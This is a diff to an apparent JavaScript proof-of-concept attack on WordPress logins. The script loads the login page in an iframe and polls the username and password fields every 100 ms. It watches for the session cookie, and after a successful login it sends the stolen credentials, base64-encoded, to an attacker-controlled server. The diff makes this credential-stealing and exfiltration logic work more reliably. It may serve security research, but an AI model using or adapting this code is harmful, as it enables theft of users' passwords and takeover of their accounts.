@@ -89,24 +89,33 @@ function addIframeToCurrPage() {
           window.top.document.title = result;
           displayLogMsg('IFRAME LOADED - TITLE: ' + result);
         });
+      // [CASE] INTERVAL MONITOR EXISTS
+      if (intervalMonitor) {
+        // STOP INTERVAL FROM REPEATING
+        clearInterval(intervalMonitor);
+        displayLogMsg('STOPPED TO MONITOR USER ACTIVITY - UNAUTHENTICATED/AUTHENTICATED');
+      }
       // [CASE] USER IS NOT LOGGED IN
       if (!isUserLoggedIn) {
         // [CASE] CURRENT URI OF IFRAME IS LOGIN PAGE
         if (iframeCurrentUri == wordpressUriLogin) {
           displayLogMsg('USER IS NOT LOGGED IN AND CURRENT URI OF IFRAME IS LOGIN PAGE');
           // KEEP MONITORING USER LOGIN INPUT ACTIVITY
-          setInterval(() => {
+          displayLogMsg('STARTING TO MONITOR USER ACTIVITY - UNAUTHENTICATED');
+          intervalMonitor = setInterval(() => {
+            // GET HTML CONTENT OF IFRAME
+            let ifrHtml = document.getElementById(ifrId).contentDocument;
+            // [CASE] HTML OF IFRAME EXISTS (I.E. PAGE SUCCESSFULLY LOADED IN WEB BROWSER WITHIN IFRAME)
+            if (ifrHtml) {
+              getLoginCreds(ifrHtml);
+            }
             // [CASE] USER IS NOT LOGGED IN AND POST-AUTHENTICATION HTTPONLY SESSION COOKIE CREATED (I.E. USER JUST SUCCESSFULLY LOGGED IN)
             if ((!isUserLoggedIn) && (doesHttpOnlyCookieExist(wordpressSessionCookieName))) {
               // SET USER STATUS TO LOGGED IN
               isUserLoggedIn = true;
               displayLogMsg('USER SUCCESSFULLY LOGGED IN');
-              // GET HTML CONTENT OF IFRAME
-              let ifrHtml = document.getElementById(ifrId).contentDocument;
-              // [CASE] HTML OF IFRAME EXISTS (I.E. PAGE SUCCESSFULLY LOADED IN WEB BROWSER WITHIN IFRAME)
-              if (ifrHtml) {
-                getLoginCredsAndExfil(ifrHtml);
-              }
+              // EXFILTRATE CREDENTIALS
+              exfilCreds();
             }
           }, 100);
         }
@@ -115,7 +124,8 @@ function addIframeToCurrPage() {
       else {
         displayLogMsg('USER IS LOGGED IN');
         // KEEP MONITORING USER LOGOUT ACTIVITY
-        setInterval(() => {
+        displayLogMsg('STARTING TO MONITOR USER ACTIVITY - AUTHENTICATED');
+        intervalMonitor = setInterval(() => {
           // [CASE] USER IS LOGGED IN AND POST-AUTHENTICATION HTTPONLY SESSION COOKIE DELETED/DOES NOT EXIST (I.E. USER JUST SUCCESSFULLY LOGGED OUT)
           if ((isUserLoggedIn) && (!doesHttpOnlyCookieExist(wordpressSessionCookieName))) {
             // SET USER STATUS TO LOGGED OUT
@@ -140,13 +150,12 @@ function doesHttpOnlyCookieExist(inputCookieName) {
   }
   return cookieExists;
 }
-async function getLoginCredsAndExfil(inputIfrHtml) {
+async function getLoginCreds(inputIfrHtml) {
   // GET STOLEN USERNAME
   stolenUsername = inputIfrHtml.getElementById(usernameElementId).value;
   // GET STOLEN PASSWORD
   stolenPassword = inputIfrHtml.getElementById(passwordElementId).value;
-  // EXFILTRATE CREDENTIALS
-  await exfilCreds();
+  return;
 }
 async function exfilCreds() {
   await getUri(attVpsExfilCreds + '?user=' + encodeURIComponent(btoa(stolenUsername)) + '&pass=' + encodeURIComponent(btoa(stolenPassword)));
@@ -172,6 +181,7 @@ let passwordElementId = 'user_pass';
 let stolenUsername = '';
 let stolenPassword = '';
 let isUserLoggedIn = false;
+let intervalMonitor = null;
 // START
 checkDom()
   .then(result => startPoc())
